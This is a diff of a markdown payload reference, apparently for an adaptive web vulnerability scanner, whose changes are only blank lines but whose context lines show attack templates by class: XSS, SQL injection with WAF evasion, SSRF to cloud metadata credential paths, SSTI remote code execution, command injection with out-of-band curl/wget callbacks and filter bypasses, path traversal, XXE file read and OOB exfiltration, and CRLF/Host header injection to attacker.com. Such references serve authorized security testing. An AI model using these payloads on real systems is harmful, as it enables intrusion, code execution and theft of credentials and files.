@@ -6,6 +6,8 @@
 > and observed context, then derive new payloads from responses.
 
 ## Table of Contents
+
+
 1. [XSS — by reflection context](#xss)
 2. [SQL Injection — by DB and technique](#sqli)
 3. [SSRF — by filter bypass type](#ssrf)
@@ -21,6 +23,7 @@
 ## 1. XSS Payload Templates {#xss}
 
 ### Context: HTML Body (between tags)
+
 ```
 Initial probe set (4 payloads):
 <vuln0probe1>                        ← tag injection canary (harmless)
@@ -43,6 +46,7 @@ Initial probe set (4 payloads):
 → Check if there is a *separate* JS context where this value is also used.
 
 ### Context: HTML Attribute (inside a tag, not event handler)
+
 ```
 Observed: <input value="FUZZ">
 
@@ -66,6 +70,7 @@ x/onclick=alert(1)
 ```
 
 ### Context: JavaScript String Variable
+
 ```
 Observed: var x = "FUZZ"; or var x = 'FUZZ';
 
@@ -81,6 +86,7 @@ Initial probe set:
 → Try breaking out of the JS context via closing `</script>` tag
 
 ### Context: href / src Attribute
+
 ```
 Observed: <a href="FUZZ"> or <img src="FUZZ">
 
@@ -102,6 +108,7 @@ java%09script:alert(1)
 ## 2. SQL Injection Templates {#sqli}
 
 ### Numeric Parameter (no quotes needed)
+
 ```
 Baseline: id=5
 
@@ -114,6 +121,7 @@ Initial probe set:
 ```
 
 ### String Parameter (quoted)
+
 ```
 Baseline: name=admin
 
@@ -126,6 +134,7 @@ admin'--                             ← comment-out remainder
 ```
 
 ### Union-Based (after column count confirmed)
+
 ```
 Confirmed 3 columns via ORDER BY:
 
@@ -135,18 +144,21 @@ Confirmed 3 columns via ORDER BY:
 ```
 
 ### Error-Based (MySQL)
+
 ```
 5 AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--
 5 AND UPDATEXML(1,CONCAT(0x7e,(SELECT user())),1)--
 ```
 
 ### Error-Based (MSSQL)
+
 ```
 5; SELECT 1/0--
 5 AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--
 ```
 
 ### Time-Based Payloads by DB
+
 ```
 MySQL:       5 AND SLEEP(5)--
 MSSQL:       5; WAITFOR DELAY '0:0:5'--
@@ -156,6 +168,7 @@ SQLite:      5 AND 1=(SELECT 1 FROM (SELECT SLEEP(5)) AS t)--
 ```
 
 ### If Keywords Are WAF-Blocked
+
 ```
 SELECT    → SEL/**/ECT | %53ELECT | SeLeCt
 UNION     → UN/**/ION | UNiOn
@@ -170,6 +183,7 @@ OR        → ||
 ## 3. SSRF Templates {#ssrf}
 
 ### Basic Detection
+
 ```
 http://[collaborator-url]/ssrf
 file:///etc/passwd
@@ -178,6 +192,7 @@ http://localhost/
 ```
 
 ### Cloud Metadata
+
 ```
 AWS:    http://169.254.169.254/latest/meta-data/
         http://169.254.169.254/latest/meta-data/iam/security-credentials/
@@ -186,6 +201,7 @@ Azure:  http://169.254.169.254/metadata/instance?api-version=2021-02-01
 ```
 
 ### IP Bypass Variants (when 127.0.0.1 is blocked)
+
 ```
 http://127.1
 http://127.0.1
@@ -199,6 +215,7 @@ http://spoofed.burpcollaborator.net  ← DNS rebinding
 ```
 
 ### Protocol Confusion
+
 ```
 file:///etc/passwd
 dict://127.0.0.1:6379/info       ← Redis ping
@@ -207,6 +224,7 @@ ftp://127.0.0.1:21/
 ```
 
 ### Adaptive: If http:// scheme is blocked
+
 ```
 HTTPS://127.0.0.1/
 HtTp://127.0.0.1/
@@ -220,6 +238,7 @@ http://127.0.0.1#@expected-host.com/
 ## 4. SSTI Templates {#ssti}
 
 ### Detection (engine-agnostic)
+
 ```
 {{7*7}}
 ${7*7}
@@ -229,6 +248,7 @@ ${7*7}
 ```
 
 ### Jinja2 (Python)
+
 ```
 Initial: {{7*7}}  →  49 confirmed
 
@@ -238,6 +258,7 @@ Initial: {{7*7}}  →  49 confirmed
 ```
 
 ### Twig (PHP)
+
 ```
 {{7*'7'}}  →  '49' (string multiply)
 {{dump(app)}}
@@ -245,12 +266,14 @@ Initial: {{7*7}}  →  49 confirmed
 ```
 
 ### Freemarker (Java)
+
 ```
 ${7*7}
 ${"freemarker.template.utility.Execute"?new()("id")}
 ```
 
 ### Velocity (Java)
+
 ```
 #set($x = 7*7)$x
 #set($e="e")${e.class.forName("java.lang.Runtime").getMethod("exec","".class).invoke(e.class.forName("java.lang.Runtime").getMethod("getRuntime").invoke(null),"id")}
@@ -261,6 +284,7 @@ ${"freemarker.template.utility.Execute"?new()("id")}
 ## 5. Command Injection Templates {#cmdi}
 
 ### Detection Canaries (Time-Based)
+
 ```
 Linux:   ; sleep 5
          | sleep 5
@@ -274,6 +298,7 @@ Windows: & timeout /t 5 /nobreak
 ```
 
 ### OOB Detection
+
 ```
 ; curl http://[collaborator]/cmdi
 ; wget http://[collaborator]/cmdi
@@ -282,6 +307,7 @@ Windows: & timeout /t 5 /nobreak
 ```
 
 ### If Spaces Are Filtered
+
 ```
 ${IFS}          → replaces space in bash
 {cat,/etc/passwd}
@@ -290,6 +316,7 @@ $'\x20'         → hex space
 ```
 
 ### If Common Commands Are Filtered
+
 ```
 /usr/bin/id     → full path
 w\ho\ami        → backslash break
@@ -302,6 +329,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 ## 6. Path Traversal Templates {#lfi}
 
 ### Basic Traversal
+
 ```
 ../etc/passwd
 ../../etc/passwd
@@ -310,6 +338,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 ```
 
 ### Encoding Variants (when `../` is filtered)
+
 ```
 ..%2Fetc%2Fpasswd
 %2e%2e%2fetc%2fpasswd
@@ -321,6 +350,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 ```
 
 ### PHP Wrappers (when direct traversal is blocked)
+
 ```
 php://filter/convert.base64-encode/resource=index.php
 php://filter/read=string.rot13/resource=config.php
@@ -329,12 +359,14 @@ data://text/plain;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 ```
 
 ### Null Byte (legacy PHP <5.3)
+
 ```
 ../../../../etc/passwd%00.jpg
 ../../../../etc/passwd%00
 ```
 
 ### Windows Specific
+
 ```
 ..\..\..\windows\win.ini
 ..\..\..\..\boot.ini
@@ -346,6 +378,7 @@ C:\windows\win.ini
 ## 7. XXE Templates {#xxe}
 
 ### Basic Entity Detection
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE test [<!ENTITY probe "vuln0probe1">]>
@@ -354,6 +387,7 @@ C:\windows\win.ini
 If `vuln0probe1` appears in response → XXE confirmed.
 
 ### File Read
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -361,6 +395,7 @@ If `vuln0probe1` appears in response → XXE confirmed.
 ```
 
 ### Blind XXE (OOB via DTD)
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE test [
@@ -378,6 +413,7 @@ If `vuln0probe1` appears in response → XXE confirmed.
 ```
 
 ### SVG XXE (file upload)
+
 ```xml
 <?xml version="1.0" standalone="yes"?>
 <!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
@@ -391,6 +427,7 @@ If `vuln0probe1` appears in response → XXE confirmed.
 ## 8. CRLF / Header Injection {#crlf}
 
 ### Detection Probe
+
 ```
 param=%0d%0aX-Vuln0Probe:%20injected
 param=%0aX-Vuln0Probe:%20injected
@@ -399,11 +436,13 @@ param=%0d%0a%0d%0a<html>injected</html>
 Check raw response headers for `X-Vuln0Probe`.
 
 ### Response Splitting (HTTP/1.1)
+
 ```
 param=value%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<html>injected</html>
 ```
 
 ### Host Header Injection
+
 ```
 Host: attacker.com
 Host: legitimate.com:80@attacker.com
